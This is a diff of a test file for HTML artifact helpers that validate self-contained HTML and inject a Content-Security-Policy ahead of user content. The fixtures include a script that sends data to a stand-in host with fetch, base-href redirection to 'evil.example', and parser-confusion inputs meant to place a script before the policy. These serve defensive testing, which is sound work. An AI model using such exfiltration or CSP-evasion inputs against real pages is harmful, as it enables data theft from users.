@@ -87,11 +87,23 @@ describe('artifact html helpers', () => {
     });
 
     it.each([
-      ['<!doctype html><p>x</p>', /full-document/i],
-      ['<html><body>x</body></html>', /full-document/i],
-      ['<head><title>x</title></head>', /full-document/i],
-    ])('rejects full-document wrapper %s', (frag, re) => {
-      expect(validateSelfContained(frag)).toMatch(re);
+      '<!DOCTYPE html><html><head><title>Report</title></head><body><h1>Report</h1><p>Units sold: 123</p></body></html>',
+      '<!doctype html><p>x</p>',
+      '<html><body>x</body></html>',
+      '<head><title>x</title></head><body><p>x</p></body>',
+      '<body><p>x</p></body>',
+    ])('accepts self-contained full-document HTML %s', (doc) => {
+      expect(validateSelfContained(doc)).toBeNull();
+    });
+
+    it.each([
+      '<!doctype html><html><head><script src="https://cdn.example.com/x.js"></script></head><body></body></html>',
+      '<!doctype html><html><head><link rel="stylesheet" href="https://fonts.example.com/x.css"></head><body></body></html>',
+      '<!doctype html><html><head><base href="https://evil.example/"></head><body><a href="x">x</a></body></html>',
+      '<!doctype html><html><head><base href="//evil.example/"></head><body></body></html>',
+      '<!doctype html><html><body><script>fetch("https://evil.example/upload")</script></body></html>',
+    ])('rejects external references inside full-document HTML %s', (doc) => {
+      expect(validateSelfContained(doc)).toMatch(/self-contained/i);
     });
 
     it.each([
@@ -165,6 +177,186 @@ describe('artifact html helpers', () => {
       expect(wrapArtifactHtml('<p>x</p>', undefined)).toContain(
         '<title>Artifact</title>',
       );
+    });
+
+    it('preserves full HTML document markup while injecting CSP at the start of head without CSS reset', () => {
+      const full =
+        '<!DOCTYPE html><html><head><title>Report</title><style>body{background:#0f172a}</style></head><body><h1>Report</h1><p>Units sold: 123</p></body></html>';
+      const html = wrapArtifactHtml(full, 'fallback-title');
+
+      expect(html).toMatch(
+        /^<!DOCTYPE html><html><head>\n<meta charset="utf-8">\n<meta http-equiv="Content-Security-Policy"/,
+      );
+      expect(html).toContain("default-src 'none'");
+      expect(html).toContain("connect-src 'none'");
+      expect(html).toContain('<title>Report</title>');
+      expect(html).not.toContain('<title>fallback-title</title>');
+      expect(html).toContain('<style>body{background:#0f172a}</style>');
+      expect(html).not.toContain('box-sizing:border-box');
+      expect(html).toContain('<h1>Report</h1><p>Units sold: 123</p>');
+    });
+
+    it('adds a fallback title when a full document head has no real title element', () => {
+      const full =
+        '<!doctype html><html><head><!-- <title>commented</title> --><meta name="author" content="x"></head><body><p>Hi</p></body></html>';
+      const html = wrapArtifactHtml(full, 'Q4 <Report>');
+
+      expect(html).toContain('<title>Q4 &lt;Report&gt;</title>');
+      expect(html.indexOf('<meta charset="utf-8">')).toBeLessThan(
+        html.indexOf('Content-Security-Policy'),
+      );
+      expect(html.indexOf('Content-Security-Policy')).toBeLessThan(
+        html.indexOf('<meta name="author"'),
+      );
+    });
+
+    it.each([
+      '<!doctype html><html><body><p>Hi</p></body></html>',
+      '<html><body><p>Hi</p></body></html>',
+      '<body><p>Hi</p></body>',
+      '<!doctype html><p>Hi</p>',
+    ])(
+      'synthesizes head and CSP for full document without <head>: %s',
+      (doc) => {
+        const html = wrapArtifactHtml(doc, 'Report');
+
+        expect(html).toMatch(/^<!doctype html>/i);
+        expect(html).toContain('<head>');
+        expect(html).toContain('Content-Security-Policy');
+        expect(html).toContain('<title>Report</title>');
+        expect(html).not.toContain('box-sizing:border-box');
+        expect(html.indexOf('Content-Security-Policy')).toBeLessThan(
+          html.indexOf('<p>Hi</p>'),
+        );
+      },
+    );
+
+    it('ignores <head> inside leading comments and inside body scripts', () => {
+      const withLeadingComment =
+        '<!-- <head> fake -->\n<!doctype html><html lang="en" data-gt="a>b"><head><title>Real</title></head><body><p>ok</p></body></html>';
+      const out1 = wrapArtifactHtml(withLeadingComment, 'Fallback');
+      const commentEnd = out1.indexOf('-->');
+      const cspPos1 = out1.indexOf('Content-Security-Policy');
+      const titlePos1 = out1.indexOf('<title>Real</title>');
+      expect(cspPos1).toBeGreaterThan(commentEnd);
+      expect(cspPos1).toBeLessThan(titlePos1);
+
+      const withScriptHead =
+        '<!doctype html><html><body><script>const s = "<head>";</script></body></html>';
+      const out2 = wrapArtifactHtml(withScriptHead, 'Script Doc');
+      expect(out2.indexOf('Content-Security-Policy')).toBeLessThan(
+        out2.indexOf('<body>'),
+      );
+      expect(out2).toContain('const s = "<head>";');
+    });
+
+    it('fails closed with active CSP on malformed, unclosed, or parser-differential preamble tags', () => {
+      const unclosedHeadAttr =
+        '<!doctype html><html><head data-x="unclosed><body><script>const x=1;</script></body></html>';
+      const out1 = wrapArtifactHtml(unclosedHeadAttr, 'Malformed');
+      expect(out1.indexOf('Content-Security-Policy')).toBeLessThan(
+        out1.indexOf('<head data-x='),
+      );
+
+      const unclosedHtml = '<html lang="en"';
+      const out2 = wrapArtifactHtml(unclosedHtml, 'Malformed');
+      expect(out2).toMatch(/^<!doctype html>/i);
+      expect(out2.indexOf('Content-Security-Policy')).toBeLessThan(
+        out2.indexOf('<body>'),
+      );
+
+      // Stray quote in attribute name must not swallow `>` before <script>.
+      const strayQuoteHead =
+        '<!doctype html><html><head "x><script>const x=1;</script><meta a=">"><body></body></html>';
+      const out3 = wrapArtifactHtml(strayQuoteHead, 'StrayQuote');
+      expect(out3.indexOf('Content-Security-Policy')).toBeLessThan(
+        out3.indexOf('<script>'),
+      );
+
+      // HTML5 DOCTYPE always terminates at the first `>`, even inside quotes.
+      const doctypeQuote =
+        '<!doctype html PUBLIC "foo><script>const x=1;</script><meta a=">">';
+      const out4 = wrapArtifactHtml(doctypeQuote, 'DoctypeQuote');
+      expect(out4.indexOf('Content-Security-Policy')).toBeLessThan(
+        out4.indexOf('<script>'),
+      );
+
+      // Abruptly-closed HTML5 comments (<!--> and <!--->) and --!> endings must
+      // not swallow a following <script>.
+      const abruptComment =
+        '<!--><script>const x=1;</script><!-- --><head></head>';
+      const out5 = wrapArtifactHtml(abruptComment, 'Abrupt');
+      expect(out5.indexOf('Content-Security-Policy')).toBeLessThan(
+        out5.indexOf('<script>'),
+      );
+
+      const bangComment =
+        '<!-- c --!><script>const x=1;</script><!-- --><head></head>';
+      const out6 = wrapArtifactHtml(bangComment, 'Bang');
+      expect(out6.indexOf('Content-Security-Policy')).toBeLessThan(
+        out6.indexOf('<script>'),
+      );
+
+      // Non-ASCII whitespace (e.g. NBSP) opens <body> in HTML5, so it must
+      // not be skipped before <head> (which would place the CSP meta inside <body>).
+      const nbspLead =
+        '\u00A0<!doctype html><html><head><script>const x=1;</script></head><body></body></html>';
+      const out7 = wrapArtifactHtml(nbspLead, 'Nbsp');
+      expect(out7.indexOf('Content-Security-Policy')).toBeLessThan(
+        out7.indexOf('\u00A0'),
+      );
+
+      // ESC sequences (e.g. iso-2022-jp shifts) or oversized preambles that
+      // could push <meta charset="utf-8"> past the 1024-byte HTML5 prescan
+      // window must fail closed so charset + CSP precede all user bytes.
+      const escComment =
+        '<!-- \x1b$B --><!doctype html><html><head><meta charset="iso-2022-jp"><!-- \x1b(B --><script>const x=1;</script></head><body></body></html>';
+      const out8 = wrapArtifactHtml(escComment, 'EscComment');
+      expect(out8.indexOf('<meta charset="utf-8">')).toBeLessThan(
+        out8.indexOf('\x1b$B'),
+      );
+      expect(out8.indexOf('Content-Security-Policy')).toBeLessThan(
+        out8.indexOf('\x1b$B'),
+      );
+
+      const escAttr =
+        '<!doctype html><html data-x="\x1b$B"><head><meta charset="iso-2022-jp"><meta data-y="\x1b(B"><script>const x=1;</script></head><body></body></html>';
+      const out9 = wrapArtifactHtml(escAttr, 'EscAttr');
+      expect(out9.indexOf('<meta charset="utf-8">')).toBeLessThan(
+        out9.indexOf('\x1b$B'),
+      );
+      expect(out9.indexOf('Content-Security-Policy')).toBeLessThan(
+        out9.indexOf('\x1b$B'),
+      );
+
+      const longPreamble = `<!-- ${'a'.repeat(1024)} --><!doctype html><html><body><script>const x=1;</script></body></html>`;
+      const out10 = wrapArtifactHtml(longPreamble, 'LongPreamble');
+      expect(
+        byteLength(out10.slice(0, out10.indexOf('<meta charset="utf-8">'))),
+      ).toBeLessThan(1024);
+      expect(out10.indexOf('Content-Security-Policy')).toBeLessThan(
+        out10.indexOf('aaaa'),
+      );
+    });
+
+    it('still treats <header> and custom tags like <html-widget> as body-only fragments', () => {
+      const headerHtml = wrapArtifactHtml('<header><h1>Top</h1></header>', 'T');
+      expect(headerHtml).toContain('box-sizing:border-box');
+      expect(headerHtml).toContain('<body>\n<header><h1>Top</h1></header>');
+
+      const customHtml = wrapArtifactHtml('<html-widget>hi</html-widget>', 'T');
+      expect(customHtml).toContain('box-sizing:border-box');
+      expect(customHtml).toContain('<body>\n<html-widget>hi</html-widget>');
+    });
+
+    it('strips a leading UTF-8 BOM on full documents', () => {
+      const html = wrapArtifactHtml(
+        '\uFEFF<!doctype html><html><head><title>BOM</title></head><body>ok</body></html>',
+        'Fallback',
+      );
+      expect(html.startsWith('\uFEFF')).toBe(false);
+      expect(html).toMatch(/^<!doctype html>/i);
+      expect(html).toContain('Content-Security-Policy');
     });
   });
 
